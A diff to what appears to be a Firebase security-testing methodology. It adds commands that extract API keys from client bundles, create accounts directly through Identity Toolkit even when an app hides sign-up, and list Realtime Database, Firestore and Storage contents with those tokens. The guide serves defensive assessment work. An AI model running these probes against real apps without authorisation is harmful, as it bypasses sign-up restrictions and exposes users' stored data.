@@ -67,13 +67,36 @@ From client bundle:
 firebase.apps[0].options
 ```
 
+Without a browser: `grep -oE '"?(apiKey|projectId|storageBucket|databaseURL)"?\s*:\s*"[^"]+"' js/files/*` (recon's JS folder) or the APK's `res/values/strings.xml` (`google_api_key`, `firebase_database_url`).
+
 **Obtain Principals**
 - Unauthenticated
 - Anonymous (if enabled)
 - Basic user A, user B
 - Staff/admin (if available)
 
-Capture ID tokens for each.
+Capture ID tokens for each — no SDK needed:
+
+```bash
+K=<apiKey>; P=<projectId>; B=<storageBucket>; DB=https://$P-default-rtdb.firebaseio.com   # or databaseURL
+# anonymous / email sign-up straight against Identity Toolkit (works even when the app hides sign-up)
+curl -s "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=$K" -H 'Content-Type: application/json' -d '{"returnSecureToken":true}' | jq -r .idToken
+curl -s "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=$K" -H 'Content-Type: application/json' \
+     -d '{"email":"<you+fb1@your-mailbox>","password":"<strong>","returnSecureToken":true}' | jq -r .idToken
+T=<idToken>
+# Realtime Database: top-level keys only
+curl -s "$DB/.json?shallow=true"; curl -s "$DB/.json?shallow=true&auth=$T"
+# Firestore: list a guessed collection (names from the bundle: collection("users"))
+curl -s "https://firestore.googleapis.com/v1/projects/$P/databases/(default)/documents/users?pageSize=3" -H "Authorization: Bearer $T"
+# Storage: both front doors
+curl -s "https://firebasestorage.googleapis.com/v0/b/$B/o?maxResults=5" -H "Authorization: Firebase $T"
+curl -s "https://storage.googleapis.com/storage/v1/b/$B/o?maxResults=5"
+```
+
+Sign-up succeeding when the product is invite-only is itself worth noting; every
+rule test above then runs as that self-made user. Write tests: create one
+document named `baz-<token>` under a path you should not write, read it back,
+delete it.
 
 ## Key Vulnerabilities
 
